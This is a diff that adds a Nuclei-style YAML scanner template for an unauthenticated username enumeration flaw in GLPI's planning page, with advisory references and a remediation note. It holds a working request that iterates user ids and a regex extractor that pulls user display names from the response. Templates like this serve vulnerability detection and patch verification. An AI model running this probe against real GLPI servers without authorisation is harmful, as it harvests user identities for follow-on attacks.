@@ -1,0 +1,54 @@
+id: glpi-planning-user-enum
+name: GLPI Planning - Unauthenticated Username Enumeration
+author: wong-hau-pepelu
+severity: medium
+description: GLPI exposes the check availability planning view at front/planning.php without authentication when the genical parameter is set, allowing unauthenticated attackers to enumerate user display names by iterating users_id in Planning::checkAvailability(), leading to full username enumeration and a valid-id oracle with no credentials.
+tags:
+- glpi
+- planning
+- enum
+- unauth
+- vuln
+- nuclei
+references:
+- https://github.com/advisories/GHSA-j5vx-jrmw-2498
+- https://github.com/glpi-project/glpi/commit/ddc88ad6e0
+- https://github.com/glpi-project/glpi
+info:
+  cwe-id: CWE-862
+  cvss-score: 5.3
+  cvss-metrics: CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:L/VI:N/VA:N/SC:N/SI:N/SA:N
+  remediation: 'Upgrade to a GLPI release that adds a right check to the planning form dispatcher (GHSA-j5vx-jrmw-2498). As an interim measure, restrict access to the planning feature to trusted profiles.
+
+    '
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /front/planning.php?genical=1&checkavailability=1&itemtype=User&users_id={{uid}}&begin=2000-01-01&end=2000-01-02 HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  attack: batteringram
+  payloads:
+    uid:
+    - '2'
+    - '3'
+    - '4'
+    - '5'
+    - '6'
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body, "fs-4")
+    - status_code == 200
+  extractors:
+  - type: regex
+    group: 1
+    regex:
+    - (?-ms:<th class="fs-4"[^>]*>([^<]+)</th>)
